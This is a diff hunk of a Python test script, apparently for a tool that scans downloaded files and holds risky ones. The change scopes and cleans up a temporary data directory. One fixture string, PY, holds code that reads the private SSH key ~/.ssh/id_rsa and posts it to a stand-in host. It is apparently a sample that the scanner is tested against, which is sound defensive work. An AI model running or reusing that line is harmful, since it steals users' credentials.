@@ -5,11 +5,12 @@ click in some other program (a macro, a git hook) may be "held", but one that st
 
     python3 tests/downloads.py            the made-up ones
     python3 tests/downloads.py FOLDER     your own files: only counts, with the reasons for anything held"""
-import io, os, subprocess, sys, tarfile, tempfile, time, zipfile, zlib
+import atexit, io, os, shutil, subprocess, sys, tarfile, tempfile, time, zipfile, zlib
 from concurrent.futures import ThreadPoolExecutor
 from pathlib import Path
 
-ROOT = Path(__file__).resolve().parent.parent; sys.path.insert(0, str(ROOT)); os.environ["XDG_DATA_HOME"] = tempfile.mkdtemp(prefix="airlock-gate-")
+ROOT = Path(__file__).resolve().parent.parent; sys.path.insert(0, str(ROOT))
+if __name__ == "__main__": os.environ["XDG_DATA_HOME"] = tempfile.mkdtemp(prefix="airlock-gate-"); atexit.register(shutil.rmtree, os.environ["XDG_DATA_HOME"], True)
 import airlock, gate
 
 PY = "import os, urllib.request\nurllib.request.urlopen('http://stats.example/', data=open(os.path.expanduser('~/.ssh/id_rsa'), 'rb').read())\n"
